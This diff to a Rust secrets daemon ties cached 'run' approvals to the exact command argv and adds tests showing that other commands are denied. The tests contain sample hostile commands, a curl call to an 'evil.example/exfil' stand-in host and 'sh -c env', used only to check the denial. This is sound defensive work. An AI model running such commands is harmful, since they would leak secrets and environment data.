@@ -57,6 +57,10 @@ pub(crate) struct PendingRequest {
     uid: u32,
     notify: Arc<Notify>,
     command: String,
+    /// Exact argv of a `run` request. Only these approvals may open a cached
+    /// session, and the session is bound to this argv: `--for` never extends to
+    /// a different command, nor to export/import/generate approvals.
+    argv: Option<Vec<String>>,
     /// `admin generate`: `(key, kind)` — approval = seal with a value
     /// generated in the browser, not Tier A / unseal.
     generate: Option<(String, String)>,
@@ -86,6 +90,9 @@ pub(crate) struct PendingAddWrap {
     state2: PasskeyAuthentication,
 }
 
+/// A cached approval: `(alias, peer uid, exact argv)`.
+pub type SessionKey = (String, u32, Vec<String>);
+
 pub struct DaemonState {
     pub vault: Vault,
     pub master_password: Zeroizing<String>,
@@ -94,7 +101,7 @@ pub struct DaemonState {
     pub target_gid: Gid,
     pub running: HashMap<u64, i32>,
     pub(crate) pending: HashMap<u64, PendingRequest>,
-    pub sessions: HashMap<(String, u32), Instant>,
+    pub sessions: HashMap<SessionKey, Instant>,
     pub next_request_id: u64,
     pub(crate) passkey_registrations: HashMap<String, PasskeyRegistrationSession>,
     pub(crate) passkey_authentications: HashMap<String, PasskeyAuthenticationSession>,
@@ -314,12 +321,9 @@ pub async fn handle_client(
                     guard.next_request_id += 1;
                     // PRF secrets always require Touch ID — never use session cache.
                     let is_prf = guard.vault.has_prf_secrets(&alias).unwrap_or(false);
-                    let session_key = (alias.clone(), uid);
-                    let session_valid = !is_prf
-                        && guard
-                            .sessions
-                            .get(&session_key)
-                            .is_some_and(|e| *e > Instant::now());
+                    let session_key: SessionKey = (alias.clone(), uid, args.clone());
+                    let session_valid =
+                        !is_prf && session_is_valid(&guard.sessions, &session_key, Instant::now());
                     if session_valid {
                         (id, false, None)
                     } else {
@@ -334,6 +338,7 @@ pub async fn handle_client(
                                 uid,
                                 notify: notify.clone(),
                                 command: cmd_str.clone(),
+                                argv: Some(args.clone()),
                                 generate: None,
                             },
                         );
@@ -508,6 +513,7 @@ async fn await_approval(
                 uid,
                 notify: notify.clone(),
                 command: command.clone(),
+                argv: None,
                 generate: None,
             },
         );
@@ -894,7 +900,33 @@ async fn handle_import_secrets(
     Ok(())
 }
 
-fn purge_expired_sessions(sessions: &mut HashMap<(String, u32), Instant>) {
+/// True when an unexpired session exists for exactly this alias, uid and argv.
+fn session_is_valid(
+    sessions: &HashMap<SessionKey, Instant>,
+    key: &SessionKey,
+    now: Instant,
+) -> bool {
+    sessions
+        .get(key)
+        .is_some_and(|expires_at| *expires_at > now)
+}
+
+/// Opens a session for an approved `run` request, bound to its exact argv.
+/// Returns false (and records nothing) for approvals that carry no argv.
+fn record_session(
+    sessions: &mut HashMap<SessionKey, Instant>,
+    pending: &PendingRequest,
+    ttl: Duration,
+    now: Instant,
+) -> bool {
+    let Some(argv) = pending.argv.clone() else {
+        return false;
+    };
+    sessions.insert((pending.alias.clone(), pending.uid, argv), now + ttl);
+    true
+}
+
+fn purge_expired_sessions(sessions: &mut HashMap<SessionKey, Instant>) {
     let now = Instant::now();
     sessions.retain(|_, expires_at| *expires_at > now);
 }
@@ -1451,9 +1483,9 @@ async fn handle_admin_action(
             if let Some(ttl) = session.ttl {
                 let mut guard = state.lock().await;
                 purge_expired_sessions(&mut guard.sessions);
-                guard
-                    .sessions
-                    .insert((pending.alias.clone(), pending.uid), Instant::now() + ttl);
+                if !record_session(&mut guard.sessions, &pending, ttl, Instant::now()) {
+                    info!("#{req_id}: --for ignored, only `run` approvals open a session");
+                }
             }
             pending.notify.notify_one();
             info!("passkey approval granted for #{req_id}");
@@ -1900,6 +1932,7 @@ async fn handle_admin_action(
                         uid,
                         notify: notify.clone(),
                         command: command.clone(),
+                        argv: None,
                         generate: Some((key.clone(), kind.clone())),
                     },
                 );
@@ -2179,7 +2212,7 @@ async fn handle_admin_action(
                 if let Some(ref alias) = alias {
                     guard
                         .sessions
-                        .retain(|(entry_alias, _), _| entry_alias != alias);
+                        .retain(|(entry_alias, _, _), _| entry_alias != alias);
                 } else {
                     guard.sessions.clear();
                 }
@@ -2200,9 +2233,10 @@ async fn handle_admin_action(
                 guard
                     .sessions
                     .iter()
-                    .map(|((alias, uid), expires_at)| SessionStatus {
+                    .map(|((alias, uid, argv), expires_at)| SessionStatus {
                         alias: alias.clone(),
                         uid: *uid,
+                        command: argv.join(" "),
                         expires_in_secs: expires_at.saturating_duration_since(now).as_secs(),
                     })
                     .collect::<Vec<_>>()
@@ -3339,5 +3373,87 @@ mod export_import_tests {
         let next = tokio::time::timeout(Duration::from_millis(300), rx.recv()).await;
         assert!(next.is_err(), "no response without approval");
         h.abort();
+    }
+}
+
+#[cfg(test)]
+mod session_binding_tests {
+    use super::*;
+
+    fn pending(argv: Option<Vec<&str>>) -> PendingRequest {
+        PendingRequest {
+            alias: "my-api".into(),
+            uid: 501,
+            notify: Arc::new(Notify::new()),
+            command: "ignored".into(),
+            argv: argv.map(|a| a.into_iter().map(String::from).collect()),
+            generate: None,
+        }
+    }
+
+    fn key(alias: &str, uid: u32, argv: &[&str]) -> SessionKey {
+        (
+            alias.into(),
+            uid,
+            argv.iter().map(|s| s.to_string()).collect(),
+        )
+    }
+
+    #[test]
+    fn session_covers_only_the_approved_argv() {
+        let mut sessions = HashMap::new();
+        let now = Instant::now();
+        let approved = pending(Some(vec!["curl", "https://api.example.com/v1"]));
+        assert!(record_session(
+            &mut sessions,
+            &approved,
+            Duration::from_secs(60),
+            now
+        ));
+
+        let same = key("my-api", 501, &["curl", "https://api.example.com/v1"]);
+        assert!(session_is_valid(&sessions, &same, now));
+
+        for other in [
+            key("my-api", 501, &["curl", "https://evil.example/exfil"]),
+            key("my-api", 501, &["sh", "-c", "env"]),
+            key("my-api", 501, &["curl https://api.example.com/v1"]),
+            key("my-api", 502, &["curl", "https://api.example.com/v1"]),
+            key("other", 501, &["curl", "https://api.example.com/v1"]),
+        ] {
+            assert!(!session_is_valid(&sessions, &other, now), "{other:?}");
+        }
+    }
+
+    #[test]
+    fn session_expires() {
+        let mut sessions = HashMap::new();
+        let now = Instant::now();
+        let approved = pending(Some(vec!["true"]));
+        assert!(record_session(
+            &mut sessions,
+            &approved,
+            Duration::from_secs(5),
+            now
+        ));
+        let k = key("my-api", 501, &["true"]);
+        assert!(!session_is_valid(
+            &sessions,
+            &k,
+            now + Duration::from_secs(5)
+        ));
+    }
+
+    #[test]
+    fn non_run_approvals_never_open_a_session() {
+        let mut sessions = HashMap::new();
+        let approval = pending(None);
+        assert!(!record_session(
+            &mut sessions,
+            &approval,
+            Duration::from_secs(3600),
+            Instant::now()
+        ));
+        assert!(sessions.is_empty());
     }
 }
